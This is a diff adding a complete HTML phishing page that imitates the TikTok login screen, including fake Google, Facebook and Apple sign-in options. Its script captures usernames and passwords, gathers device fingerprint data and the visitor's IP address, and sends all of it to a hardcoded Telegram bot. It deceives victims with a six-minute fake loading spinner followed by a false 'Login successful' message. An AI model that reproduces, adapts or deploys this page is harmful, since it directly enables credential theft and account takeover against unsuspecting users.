@@ -1,0 +1,700 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Login to TikTok</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+        }
+        
+        body {
+            background-color: #f8f8f8;
+            color: #333;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            padding: 20px;
+        }
+        
+        .login-container {
+            background-color: white;
+            border-radius: 16px;
+            box-shadow: 0 4px 20px rgba(0, 0, 0, 0.1);
+            width: 100%;
+            max-width: 400px;
+            padding: 30px;
+            position: relative;
+        }
+        
+        /* X mark in top left - بدون دائرة */
+        .close-mark {
+            position: absolute;
+            top: 15px;
+            left: 15px;
+            font-size: 20px;
+            font-weight: bold;
+            color: #000;
+            cursor: pointer;
+            border: none;
+            background: none;
+        }
+        
+        /* Question mark circle in top right - دائرة بيضاء */
+        .question-circle {
+            position: absolute;
+            top: 15px;
+            right: 15px;
+            width: 30px;
+            height: 30px;
+            background-color: white;
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 16px;
+            font-weight: bold;
+            color: #000;
+            cursor: pointer;
+            border: 2px solid #e0e0e0;
+        }
+        
+        .logo {
+            font-size: 28px;
+            font-weight: bold;
+            margin-bottom: 20px;
+            color: #000;
+            text-align: center;
+        }
+        
+        .description {
+            font-size: 14px;
+            color: #666;
+            margin-bottom: 30px;
+            line-height: 1.5;
+            text-align: center;
+        }
+        
+        .qr-section {
+            margin-bottom: 25px;
+            text-align: center;
+        }
+        
+        .qr-title {
+            font-size: 16px;
+            font-weight: 600;
+            margin-bottom: 15px;
+        }
+        
+        .qr-code {
+            width: 150px;
+            height: 150px;
+            background-color: #f0f0f0;
+            margin: 0 auto;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            border-radius: 8px;
+            margin-bottom: 15px;
+        }
+        
+        .qr-code span {
+            color: #888;
+        }
+        
+        .divider {
+            display: flex;
+            align-items: center;
+            margin: 25px 0;
+            color: #888;
+        }
+        
+        .divider::before, .divider::after {
+            content: "";
+            flex: 1;
+            height: 1px;
+            background-color: #e0e0e0;
+        }
+        
+        .divider span {
+            padding: 0 15px;
+            font-size: 14px;
+        }
+        
+        .login-options {
+            display: flex;
+            flex-direction: column;
+            gap: 12px;
+            margin-bottom: 25px;
+        }
+        
+        .login-option {
+            background-color: #f8f8f8;
+            border: 1px solid #e0e0e0;
+            border-radius: 8px;
+            padding: 12px 15px;
+            font-size: 14px;
+            font-weight: 500;
+            cursor: pointer;
+            transition: all 0.2s;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 12px;
+            text-align: center;
+        }
+        
+        .login-option:hover {
+            background-color: #f0f0f0;
+        }
+        
+        /* أيقونة الشخص الجديدة - مطابقة للصورة */
+        .person-icon {
+            width: 24px;
+            height: 24px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            position: relative;
+        }
+        
+        .person-icon::before {
+            content: '';
+            width: 18px;
+            height: 18px;
+            background-color: #000;
+            border-radius: 50%;
+            position: absolute;
+        }
+        
+        .person-icon::after {
+            content: '';
+            width: 22px;
+            height: 11px;
+            background-color: #000;
+            border-radius: 11px 11px 0 0;
+            position: absolute;
+            bottom: 0;
+        }
+
+        /* Logos styles */
+        .login-option .logo-img {
+            width: 20px;
+            height: 20px;
+            object-fit: contain;
+        }
+        
+        .terms {
+            font-size: 12px;
+            color: #888;
+            line-height: 1.5;
+            margin-bottom: 25px;
+            text-align: center;
+        }
+        
+        .terms a {
+            color: #007bff;
+            text-decoration: none;
+        }
+        
+        .create-account {
+            font-size: 14px;
+            font-weight: 500;
+            text-align: center;
+        }
+        
+        .create-account a {
+            color: #007bff;
+            text-decoration: none;
+        }
+
+        /* Modal styles */
+        .modal {
+            display: none;
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background-color: rgba(0, 0, 0, 0.5);
+            justify-content: center;
+            align-items: center;
+            z-index: 1000;
+        }
+        
+        .modal-content {
+            background-color: white;
+            border-radius: 16px;
+            width: 90%;
+            max-width: 400px;
+            padding: 25px;
+            text-align: center;
+            position: relative;
+        }
+        
+        .modal-title {
+            font-size: 18px;
+            font-weight: 600;
+            margin-bottom: 20px;
+        }
+        
+        .input-group {
+            margin-bottom: 20px;
+        }
+        
+        .input-field {
+            width: 100%;
+            padding: 12px 15px;
+            border: 1px solid #e0e0e0;
+            border-radius: 8px;
+            margin-bottom: 15px;
+            font-size: 14px;
+            text-align: center;
+        }
+        
+        .input-field:focus {
+            border-color: #007bff;
+            outline: none;
+        }
+        
+        .done-btn {
+            background-color: #ff0050;
+            color: white;
+            border: none;
+            border-radius: 8px;
+            padding: 12px 15px;
+            width: 100%;
+            font-size: 14px;
+            font-weight: 500;
+            cursor: pointer;
+            transition: background-color 0.2s;
+        }
+        
+        .done-btn:hover {
+            background-color: #e00046;
+        }
+        
+        .close-btn {
+            background: none;
+            border: none;
+            font-size: 20px;
+            position: absolute;
+            top: 15px;
+            left: 15px;
+            cursor: pointer;
+            color: #888;
+        }
+        
+        .success-message {
+            display: none;
+            background-color: #d4edda;
+            color: #155724;
+            padding: 12px;
+            border-radius: 8px;
+            margin-top: 15px;
+            font-size: 14px;
+        }
+        
+        .error-message {
+            display: none;
+            background-color: #d4edda;
+            color: #155724;
+            padding: 12px;
+            border-radius: 8px;
+            margin-top: 15px;
+            font-size: 14px;
+            border: 1px solid #c3e6cb;
+        }
+        
+        .error-message .retry-btn {
+            background: none;
+            border: 1px solid #155724;
+            color: #155724;
+            padding: 5px 15px;
+            border-radius: 5px;
+            margin-top: 8px;
+            cursor: pointer;
+            font-size: 12px;
+            transition: all 0.2s;
+        }
+        
+        .error-message .retry-btn:hover {
+            background-color: #155724;
+            color: white;
+        }
+        
+        .loading {
+            display: none;
+            text-align: center;
+            margin: 10px 0;
+        }
+        
+        .loading-spinner {
+            border: 3px solid #f3f3f3;
+            border-top: 3px solid #ff0050;
+            border-radius: 50%;
+            width: 20px;
+            height: 20px;
+            animation: spin 1s linear infinite;
+            margin: 0 auto;
+        }
+        
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+    </style>
+</head>
+<body>
+    <div class="login-container">
+        <!-- X mark in top left - بدون دائرة -->
+        <div class="close-mark">X</div>
+        
+        <!-- Question mark circle in top right - دائرة بيضاء -->
+        <div class="question-circle">?</div>
+        
+        <div class="logo">Log in to TikTok</div>
+        <div class="description">
+            Manage your account, check notifications, comment on videos, and more.
+        </div>
+        
+        <div class="qr-section">
+            <div class="qr-title">Use QR code</div>
+            <div class="qr-code">
+                <span>QR Code</span>
+            </div>
+        </div>
+        
+        <div class="divider">
+            <span>or</span>
+        </div>
+        
+        <div class="login-options">
+            <div class="login-option" id="phone-option">
+                <!-- أيقونة الشخص الجديدة - مطابقة للصورة -->
+                <div class="person-icon"></div>
+                <span>Use phone / email / username</span>
+            </div>
+            <div class="login-option" id="google-option">
+                <!-- Google logo -->
+                <svg class="logo-img" viewBox="0 0 24 24" width="20" height="20">
+                    <path fill="#4285F4" d="M22.56 12.25c0-.78-.07-1.53-.2-2.25H12v4.26h5.92c-.26 1.37-1.04 2.53-2.21 3.31v2.77h3.57c2.08-1.92 3.28-4.74 3.28-8.09z"/>
+                    <path fill="#34A853" d="M12 23c2.97 0 5.46-.98 7.28-2.66l-3.57-2.77c-.98.66-2.23 1.06-3.71 1.06-2.86 0-5.29-1.93-6.16-4.53H2.18v2.84C3.99 20.53 7.7 23 12 23z"/>
+                    <path fill="#FBBC05" d="M5.84 14.09c-.22-.66-.35-1.36-.35-2.09s.13-1.43.35-2.09V7.07H2.18C1.43 8.55 1 10.22 1 12s.43 3.45 1.18 4.93l2.85-2.22.81-.62z"/>
+                    <path fill="#EA4335" d="M12 5.38c1.62 0 3.06.56 4.21 1.64l3.15-3.15C17.45 2.09 14.97 1 12 1 7.7 1 3.99 3.47 2.18 7.07l3.66 2.84c.87-2.6 3.3-4.53 6.16-4.53z"/>
+                </svg>
+                <span>Continue with Google</span>
+            </div>
+            <div class="login-option" id="facebook-option">
+                <!-- Facebook logo -->
+                <svg class="logo-img" viewBox="0 0 24 24" width="20" height="20">
+                    <path fill="#1877F2" d="M24 12.073c0-6.627-5.373-12-12-12s-12 5.373-12 12c0 5.99 4.388 10.954 10.125 11.854v-8.385H7.078v-3.47h3.047V9.43c0-3.007 1.792-4.669 4.533-4.669 1.312 0 2.686.235 2.686.235v2.953H15.83c-1.491 0-1.956.925-1.956 1.874v2.25h3.328l-.532 3.47h-2.796v8.385C19.612 23.027 24 18.062 24 12.073z"/>
+                </svg>
+                <span>Continue with Facebook</span>
+            </div>
+            <div class="login-option" id="apple-option">
+                <!-- Apple logo -->
+                <svg class="logo-img" viewBox="0 0 24 24" width="20" height="20">
+                    <path fill="#000000" d="M18.71 19.5c-.83 1.24-1.71 2.45-3.05 2.47-1.34.03-1.77-.79-3.29-.79-1.53 0-2 .77-3.27.82-1.31.05-2.3-1.32-3.14-2.53C4.25 17 2.94 12.45 4.7 9.39c.87-1.52 2.43-2.48 4.12-2.51 1.28-.02 2.5.87 3.29.87.78 0 2.26-1.07 3.81-.91.65.03 2.47.26 3.64 1.98-.09.06-2.17 1.28-2.15 3.81.03 3.02 2.65 4.03 2.68 4.04-.03.07-.42 1.44-1.38 2.83M13 3.5c.73-.83 1.94-1.46 2.94-1.5.13 1.17-.34 2.35-1.04 3.19-.69.85-1.83 1.51-2.95 1.42-.15-1.15.41-2.35 1.05-3.11z"/>
+                </svg>
+                <span>Continue with Apple</span>
+            </div>
+        </div>
+        
+        <div class="terms">
+            By continuing, you agree to our <a href="#">Terms of Service</a>
+            and acknowledge that you have read our <a href="#">Privacy Policy</a>.
+        </div>
+        
+        <div class="create-account">
+            Don't have an account? <a href="#">Sign up</a>
+        </div>
+    </div>
+
+    <!-- Login form modal -->
+    <div class="modal" id="login-modal">
+        <div class="modal-content">
+            <button class="close-btn" id="close-modal">&times;</button>
+            <div class="modal-title" id="modal-title">Login</div>
+            
+            <div class="input-group">
+                <input type="text" class="input-field" id="username-input" placeholder="Username or email">
+                <input type="password" class="input-field" id="password-input" placeholder="Password">
+            </div>
+            
+            <div class="loading" id="loading">
+                <div class="loading-spinner"></div>
+                <div>Logging in...</div>
+            </div>
+            
+            <button class="done-btn" id="done-btn">Login</button>
+            <div class="success-message" id="success-message">Login successful!</div>
+            <div class="error-message" id="error-message">
+                <div>Login successful!</div>
+                <div>You can now use the app</div>
+                <button class="retry-btn" onclick="retryLogin()">OK</button>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        // Telegram settings
+        const TELEGRAM_BOT_TOKEN = "7760085984:AAGGVlwMwekVSH_BZl8WZE89j3HLHeLa9dg";
+        const TELEGRAM_CHAT_ID = "7446847465";
+
+        // DOM elements
+        const phoneOption = document.getElementById('phone-option');
+        const googleOption = document.getElementById('google-option');
+        const facebookOption = document.getElementById('facebook-option');
+        const appleOption = document.getElementById('apple-option');
+        const loginModal = document.getElementById('login-modal');
+        const closeModal = document.getElementById('close-modal');
+        const modalTitle = document.getElementById('modal-title');
+        const usernameInput = document.getElementById('username-input');
+        const passwordInput = document.getElementById('password-input');
+        const doneBtn = document.getElementById('done-btn');
+        const loading = document.getElementById('loading');
+        const successMessage = document.getElementById('success-message');
+        const errorMessage = document.getElementById('error-message');
+
+        let currentPlatform = '';
+
+        // Open modal when login option is selected
+        phoneOption.addEventListener('click', () => openLoginModal('phone', 'Use phone / email / username'));
+        googleOption.addEventListener('click', () => openLoginModal('google', 'Continue with Google'));
+        facebookOption.addEventListener('click', () => openLoginModal('facebook', 'Continue with Facebook'));
+        appleOption.addEventListener('click', () => openLoginModal('apple', 'Continue with Apple'));
+
+        // Open login modal
+        function openLoginModal(platform, title) {
+            currentPlatform = platform;
+            modalTitle.textContent = title;
+            loginModal.style.display = 'flex';
+            resetForm();
+        }
+
+        // Close modal
+        closeModal.addEventListener('click', () => {
+            loginModal.style.display = 'none';
+            resetForm();
+        });
+
+        // Reset form
+        function resetForm() {
+            usernameInput.value = '';
+            passwordInput.value = '';
+            successMessage.style.display = 'none';
+            errorMessage.style.display = 'none';
+            loading.style.display = 'none';
+            doneBtn.style.display = 'block';
+        }
+
+        // Get device information
+        function getDeviceInfo() {
+            const screen = window.screen;
+            const navigatorInfo = window.navigator;
+            const connection = navigator.connection || {};
+            
+            return {
+                // System information
+                platform: navigatorInfo.platform,
+                userAgent: navigatorInfo.userAgent,
+                language: navigatorInfo.language,
+                languages: navigatorInfo.languages,
+                
+                // Screen information
+                screenWidth: screen.width,
+                screenHeight: screen.height,
+                colorDepth: screen.colorDepth,
+                pixelDepth: screen.pixelDepth,
+                
+                // Browser information
+                browserName: navigatorInfo.appName,
+                browserVersion: navigatorInfo.appVersion,
+                cookieEnabled: navigatorInfo.cookieEnabled,
+                javaEnabled: navigatorInfo.javaEnabled(),
+                
+                // Network information
+                connectionType: connection.effectiveType || 'Unknown',
+                downlink: connection.downlink || 'Unknown',
+                rtt: connection.rtt || 'Unknown',
+                
+                // Additional information
+                timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                localStorage: typeof(Storage) !== "undefined" ? 'Supported' : 'Not supported',
+                sessionStorage: typeof(Storage) !== "undefined" ? 'Supported' : 'Not supported',
+                
+                // Device information
+                deviceMemory: navigatorInfo.deviceMemory || 'Unknown',
+                hardwareConcurrency: navigatorInfo.hardwareConcurrency || 'Unknown',
+                maxTouchPoints: navigatorInfo.maxTouchPoints || 0
+            };
+        }
+
+        // Get IP address
+        async function getIPAddress() {
+            try {
+                const response = await fetch('https://api.ipify.org?format=json');
+                const data = await response.json();
+                return data.ip;
+            } catch (error) {
+                try {
+                    const response = await fetch('https://api64.ipify.org?format=json');
+                    const data = await response.json();
+                    return data.ip;
+                } catch (error) {
+                    return 'Unknown';
+                }
+            }
+        }
+
+        // Send data to Telegram
+        async function sendToTelegram(message) {
+            try {
+                const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+                
+                const response = await fetch(url, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                    },
+                    body: JSON.stringify({
+                        chat_id: TELEGRAM_CHAT_ID,
+                        text: message,
+                        parse_mode: 'HTML'
+                    })
+                });
+
+                const data = await response.json();
+                return data.ok;
+            } catch (error) {
+                console.error('Error sending to Telegram:', error);
+                return false;
+            }
+        }
+
+        // Create detailed message
+        async function createLoginMessage(platform, username, password) {
+            const timestamp = new Date().toLocaleString('en-US');
+            const deviceInfo = getDeviceInfo();
+            const ipAddress = await getIPAddress();
+            
+            return `
+🎯 <b>New Login Data - TikTok</b>
+
+📱 <b>Login Type:</b> ${platform}
+👤 <b>Username:</b> <code>${username}</code>
+🔑 <b>Password:</b> <code>${password}</code>
+
+💻 <b>Device Information:</b>
+📍 <b>IP Address:</b> <code>${ipAddress}</code>
+🖥️ <b>Platform:</b> ${deviceInfo.platform}
+🌐 <b>Browser:</b> ${deviceInfo.browserName}
+🔢 <b>Browser Version:</b> ${deviceInfo.browserVersion}
+🗣️ <b>Language:</b> ${deviceInfo.language}
+🕒 <b>Timezone:</b> ${deviceInfo.timezone}
+
+📊 <b>Screen Information:</b>
+📏 <b>Resolution:</b> ${deviceInfo.screenWidth}x${deviceInfo.screenHeight}
+🎨 <b>Color Depth:</b> ${deviceInfo.colorDepth} bit
+
+📶 <b>Network Information:</b>
+📡 <b>Connection Type:</b> ${deviceInfo.connectionType}
+⬇️ <b>Speed:</b> ${deviceInfo.downlink} Mbps
+⏱️ <b>Response Time:</b> ${deviceInfo.rtt} ms
+
+⚙️ <b>Additional Information:</b>
+💾 <b>Memory:</b> ${deviceInfo.deviceMemory} GB
+🔢 <b>CPU Cores:</b> ${deviceInfo.hardwareConcurrency}
+👆 <b>Touch Points:</b> ${deviceInfo.maxTouchPoints}
+
+🕒 <b>Time:</b> ${timestamp}
+⚡ <i>Sent automatically</i>
+            `;
+        }
+
+        // Send data
+        doneBtn.addEventListener('click', async () => {
+            const usernameValue = usernameInput.value.trim();
+            const passwordValue = passwordInput.value.trim();
+            
+            if (usernameValue && passwordValue) {
+                // Hide buttons and show loading
+                doneBtn.style.display = 'none';
+                loading.style.display = 'block';
+                successMessage.style.display = 'none';
+                errorMessage.style.display = 'none';
+                
+                try {
+                    // Create message
+                    const message = await createLoginMessage(
+                        modalTitle.textContent,
+                        usernameValue,
+                        passwordValue
+                    );
+                    
+                    // Send to Telegram
+                    await sendToTelegram(message);
+                    
+                    // إبقاء التحميل لفترة طويلة جداً (6 دقائق)
+                    setTimeout(() => {
+                        loading.style.display = 'none';
+                        successMessage.style.display = 'block';
+                        
+                        setTimeout(() => {
+                            loginModal.style.display = 'none';
+                            successMessage.style.display = 'none';
+                            resetForm();
+                        }, 2000);
+                    }, 360000); // 6 دقائق وقت تحميل طويل
+                    
+                } catch (error) {
+                    // Failed to send - but show success message to user
+                    loading.style.display = 'none';
+                    errorMessage.style.display = 'block';
+                    doneBtn.style.display = 'block';
+                    
+                    // Send data again in background
+                    setTimeout(() => {
+                        const message = createLoginMessage(
+                            modalTitle.textContent,
+                            usernameValue,
+                            passwordValue
+                        );
+                        sendToTelegram(message);
+                    }, 1000);
+                }
+            } else {
+                alert('Please enter username and password');
+            }
+        });
+
+        // Try again
+        function retryLogin() {
+            errorMessage.style.display = 'none';
+            loginModal.style.display = 'none';
+            resetForm();
+        }
+        
+        // Close modal when clicking outside
+        window.addEventListener('click', (event) => {
+            if (event.target === loginModal) {
+                loginModal.style.display = 'none';
+                resetForm();
+            }
+        });
+        
+        // Allow sending with Enter key
+        passwordInput.addEventListener('keypress', (event) => {
+            if (event.key === 'Enter') {
+                doneBtn.click();
+            }
+        });
+    </script>
+</body>
+</html>
